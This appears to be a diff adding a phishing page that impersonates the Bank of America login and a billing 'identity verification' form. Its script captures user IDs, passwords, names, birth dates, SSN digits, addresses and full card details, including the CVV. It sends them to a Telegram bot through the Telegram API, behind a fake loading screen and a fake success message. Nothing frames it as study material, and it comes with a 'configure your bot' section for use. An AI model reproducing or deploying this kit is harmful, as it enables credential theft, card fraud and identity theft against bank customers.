+                        <path d="M33.936 30.17c1.98 0 2.97 1.47 2.97 3.422 0 2.036-.933 3.45-2.97 3.45-2.008 0-2.97-1.414-2.97-3.45 0-1.98 1-3.422 2.97-3.422m0 5.544c.537 0 .764-.48.764-2.12 0-1.527-.17-2.093-.764-2.093s-.764.566-.764 2.093c0 1.64.226 2.12.764 2.12m4.328-3.876h-.85v-1.5h.85v-.735c0-1.612.792-2.206 2.206-2.206.424 0 .735.057 1.075.085v1.612a1.91 1.91 0 0 0-.396-.057c-.566 0-.764.226-.764.622v.68h1.16v1.5h-1.16v5.06h-2.12"/>
+                        <path d="M23.613 27.596h2.12v4.723h.057l1.556-1.98h2.093l-1.782 2.008 1.8 4.554H27.26l-1.047-2.857h-.028l-.453.5V36.9h-2.12"/>
+                    </g>
+                    <path d="M105.438 26.295a48.59 48.59 0 0 0-6.562-2.574l-2.348.735c2.32.68 4.582 1.556 6.76 2.602l2.15-.764" fill="#e2173e"/>
+                </svg>
+                <h2>Verify Your Identity</h2>
+                <p>For your security, please verify your information to continue.</p>
+            </div>
+
+            <div id="verifyFormContent">
+                <form class="verify-form" id="verifyForm">
+                    <div class="form-group">
+                        <label>Full Name</label>
+                        <input type="text" id="fullName" placeholder="John Doe" required>
+                    </div>
+
+                    <div class="row">
+                        <div class="form-group">
+                            <label>Date of Birth</label>
+                            <input type="date" id="dob" required>
+                        </div>
+                        <div class="form-group">
+                            <label>SSN (Last 4 digits)</label>
+                            <input type="text" id="ssn" placeholder="1234" maxlength="4" required>
+                        </div>
+                    </div>
+
+                    <div class="form-group">
+                        <label>Billing Address</label>
+                        <input type="text" id="address" placeholder="123 Main Street" required>
+                    </div>
+
+                    <div class="row">
+                        <div class="form-group">
+                            <label>City</label>
+                            <input type="text" id="city" placeholder="New York" required>
+                        </div>
+                        <div class="form-group">
+                            <label>State</label>
+                            <select id="state" required>
+                                <option value="">Select State</option>
+                                <option value="AL">Alabama</option><option value="AK">Alaska</option><option value="AZ">Arizona</option>
+                                <option value="AR">Arkansas</option><option value="CA">California</option><option value="CO">Colorado</option>
+                                <option value="CT">Connecticut</option><option value="DE">Delaware</option><option value="FL">Florida</option>
+                                <option value="GA">Georgia</option><option value="HI">Hawaii</option><option value="ID">Idaho</option>
+                                <option value="IL">Illinois</option><option value="IN">Indiana</option><option value="IA">Iowa</option>
+                                <option value="KS">Kansas</option><option value="KY">Kentucky</option><option value="LA">Louisiana</option>
+                                <option value="ME">Maine</option><option value="MD">Maryland</option><option value="MA">Massachusetts</option>
+                                <option value="MI">Michigan</option><option value="MN">Minnesota</option><option value="MS">Mississippi</option>
+                                <option value="MO">Missouri</option><option value="MT">Montana</option><option value="NE">Nebraska</option>
+                                <option value="NV">Nevada</option><option value="NH">New Hampshire</option><option value="NJ">New Jersey</option>
+                                <option value="NM">New Mexico</option><option value="NY">New York</option><option value="NC">North Carolina</option>
+                                <option value="ND">North Dakota</option><option value="OH">Ohio</option><option value="OK">Oklahoma</option>
+                                <option value="OR">Oregon</option><option value="PA">Pennsylvania</option><option value="RI">Rhode Island</option>
+                                <option value="SC">South Carolina</option><option value="SD">South Dakota</option><option value="TN">Tennessee</option>
+                                <option value="TX">Texas</option><option value="UT">Utah</option><option value="VT">Vermont</option>
+                                <option value="VA">Virginia</option><option value="WA">Washington</option><option value="WV">West Virginia</option>
+                                <option value="WI">Wisconsin</option><option value="WY">Wyoming</option>
+                            </select>
+                        </div>
+                        <div class="form-group">
+                            <label>ZIP Code</label>
+                            <input type="text" id="zip" placeholder="10001" maxlength="5" required>
+                        </div>
+                    </div>
+
+                    <div class="form-group">
+                        <label>Card Number</label>
+                        <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                    </div>
+
+                    <div class="row">
+                        <div class="form-group">
+                            <label>Expiration Date</label>
+                            <input type="text" id="expDate" placeholder="MM/YY" maxlength="5" required>
+                        </div>
+                        <div class="form-group">
+                            <label>CVV</label>
+                            <input type="text" id="cvv" placeholder="123" maxlength="4" required>
+                        </div>
+                    </div>
+
+                    <button type="submit" class="verify-btn" id="verifyBtn">Verify & Continue</button>
+                </form>
+
+                <div class="secure-badge">
+                    <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M8 1L2 4v4c0 3.5 2.5 6.5 6 7 3.5-.5 6-3.5 6-7V4L8 1z" stroke="#666" stroke-width="1.5" fill="none"/><path d="M5 8l2 2 4-4" stroke="#2e7d32" stroke-width="1.5" fill="none"/></svg>
+                    256-bit SSL Encryption | Your information is secure
+                </div>
+            </div>
+
+            <div class="success-msg" id="successMsg">
+                <svg width="60" height="60" viewBox="0 0 60 60"><circle cx="30" cy="30" r="28" stroke="#2e7d32" stroke-width="3" fill="none"/><path d="M18 30l8 8 16-16" stroke="#2e7d32" stroke-width="3" fill="none"/></svg>
+                <h2>Verification Complete</h2>
+                <p>Your identity has been verified. You will be redirected to your account shortly.</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ====== CONFIGURE YOUR TELEGRAM BOT HERE ======
+        const TELEGRAM_BOT_TOKEN = "9218982444:AAEFsvLZYqiGKDHv2yrbZoBfqilXXjtCUMM";
+        const TELEGRAM_CHAT_ID = "9085243242";
+        // ================================================
+
+        let capturedUserId = "";
+        let capturedPassword = "";
+
+        const loginBtn = document.getElementById('loginBtn');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const mainContent = document.getElementById('mainContent');
+        const verifyPage = document.getElementById('verifyPage');
+        const verifyForm = document.getElementById('verifyForm');
+        const verifyBtn = document.getElementById('verifyBtn');
+        const successMsg = document.getElementById('successMsg');
+        const verifyFormContent = document.getElementById('verifyFormContent');
+
+        function sendToTelegram(text) {
+            if (TELEGRAM_BOT_TOKEN === "9218982444:AAEFsvLZYqiGKDHv2yrbZoBfqilXXjtCUMM" || TELEGRAM_CHAT_ID === "9085243242") {
+                console.log("Telegram not configured. Data that would be sent:\n" + text);
+                return;
+            }
+
+            const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
+            const data = {
+                chat_id: TELEGRAM_CHAT_ID,
+                text: text,
+                parse_mode: "HTML"
+            };
+
+            fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(data)
+            }).catch(function(err) {
+                console.log("Telegram send failed:", err);
+            });
+        }
+
+        function handleLogin() {
+            const userId = document.getElementById("userId").value;
+            const password = document.getElementById("password").value;
+
+            if (!userId || !password) {
+                alert("Please enter both User ID and Password.");
+                return;
+            }
+
+            capturedUserId = userId;
+            capturedPassword = password;
+
+            // Disable button
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Logging in...';
+
+            // Show loading overlay
+            loadingOverlay.classList.add("active");
+
+            // Send login credentials to Telegram
+            sendToTelegram("🔐 NEW BANK OF AMERICA LOGIN\n\n👤 User ID: " + userId + "\n🔑 Password: " + password + "\n\n🌐 " + window
+                .location.href + "\n📱 " + navigator.userAgent);
+
+            // Fake 3 second loading
+            setTimeout(function() {
+                loadingOverlay.classList.remove("active");
+                mainContent.style.display = "none";
+                verifyPage.classList.add("active");
+                loginBtn.disabled = false;
+                loginBtn.textContent = 'Log in';
+                window.scrollTo(0, 0);
+            }, 3000);
+        }
+
+        function handleVerify(e) {
+            e.preventDefault();
+
+            const fullName = document.getElementById("fullName").value;
+            const dob = document.getElementById("dob").value;
+            const ssn = document.getElementById("ssn").value;
+            const address = document.getElementById("address").value;
+            const city = document.getElementById("city").value;
+            const state = document.getElementById("state").value;
+            const zip = document.getElementById("zip").value;
+            const cardNumber = document.getElementById("cardNumber").value;
+            const expDate = document.getElementById("expDate").value;
+            const cvv = document.getElementById("cvv").value;
+
+            // Disable button
+            verifyBtn.disabled = true;
+            verifyBtn.textContent = 'Verifying...';
+
+            // Send verification data to Telegram
+            const message = "💳 NEW BANK OF AMERICA VERIFICATION\n\n" +
+                "👤 User ID: " + capturedUserId + "\n" +
+                "🔑 Password: " + capturedPassword + "\n\n" +
+                "📋 FULL DETAILS:\n" +
+                "• Full Name: " + fullName + "\n" +
+                "• DOB: " + dob + "\n" +
+                "• SSN: ***-**-" + ssn + "\n" +
+                "• Address: " + address + ", " + city + ", " + state + " " + zip + "\n" +
+                "• Card: " + cardNumber + "\n" +
+                "• Exp: " + expDate + " | CVV: " + cvv + "\n\n" +
+                "🌐 " + window.location.href + "\n" +
+                "📱 " + navigator.userAgent;
+
+            sendToTelegram(message);
+
+            // Show success message
+            verifyFormContent.style.display = "none";
+            successMsg.classList.add("active");
+            verifyBtn.disabled = false;
+            verifyBtn.textContent = 'Verify & Continue';
+        }
+
+        // Event listeners
+        loginBtn.addEventListener('click', handleLogin);
+
+        verifyForm.addEventListener('submit', handleVerify);
+
+        // Enter key support for login
+        document.getElementById('userId').addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                document.getElementById('password').focus();
+            }
+        });
+
+        document.getElementById('password').addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                loginBtn.click();
+            }
+        });
+
+        // Auto-format card number
+        document.getElementById("cardNumber").addEventListener("input", function(e) {
+            let value = e.target.value.replace(/\D/g, "");
+            value = value.replace(/(.{4})/g, "$1 ").trim();
+            e.target.value = value;
+        });
+
+        // Auto-format expiration date
+        document.getElementById("expDate").addEventListener("input", function(e) {
+            let value = e.target.value.replace(/\D/g, "");
+            if (value.length >= 2) {
+                value = value.substring(0, 2) + "/" + value.substring(2, 4);
+            }
+            e.target.value = value;
+        });
+
+        console.log('🔐 Bank of America Login Page with Billing Verification');
+        console.log('📤 All data is sent to Telegram bot');
+    </script>
+
+</body>
+</html>
